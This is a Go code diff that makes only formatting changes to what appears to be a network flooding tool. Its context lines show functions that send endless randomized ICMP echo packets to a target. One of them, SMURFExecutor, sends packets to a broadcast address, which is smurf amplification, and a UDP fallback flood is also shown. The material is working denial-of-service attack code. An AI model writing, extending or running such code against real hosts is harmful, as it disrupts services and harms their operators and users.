@@ -12,7 +12,7 @@ import (
 
 func BuildICMPPacket(TypeCode byte, PayloadSize int) []byte {
     Payload := random.RandomBytes(PayloadSize)
-    Pkt := make([]byte, 8+len(Payload))
+    Pkt := make([]byte, 8 + len(Payload))
     Pkt[0] = TypeCode
     Pkt[1] = 0
     binary.BigEndian.PutUint16(Pkt[4:6], uint16(random.RandomInt(1, 65535)))
@@ -35,9 +35,9 @@ func ICMPExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
 
     for {
         select {
-            case <-Stop:
+        case <-Stop:
             return
-            default:
+        default:
         }
         Pkt := BuildICMPPacket(8, random.RandomInt(64, 1400))
         N, Err := Conn.WriteTo(Pkt, DstAddr)
@@ -59,9 +59,9 @@ func SMURFExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
 
     for {
         select {
-            case <-Stop:
+        case <-Stop:
             return
-            default:
+        default:
         }
         Pkt := BuildICMPPacket(8, random.RandomInt(512, 1400))
         N, Err := Conn.WriteTo(Pkt, BcastAddr)
@@ -84,9 +84,9 @@ func PINGExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
 
     for {
         select {
-            case <-Stop:
+        case <-Stop:
             return
-            default:
+        default:
         }
         Pkt := BuildICMPPacket(8, 64)
         N, Err := Conn.WriteTo(Pkt, DstAddr)
@@ -102,9 +102,9 @@ func ICMPFallback(Cfg *methods.Config, Stop <-chan struct{}) {
     Addr := fmt.Sprintf("%s:%d", Cfg.IP, Cfg.Port)
     for {
         select {
-            case <-Stop:
+        case <-Stop:
             return
-            default:
+        default:
         }
         Conn, Err := net.DialTimeout("udp", Addr, 2*time.Second)
         if Err != nil {
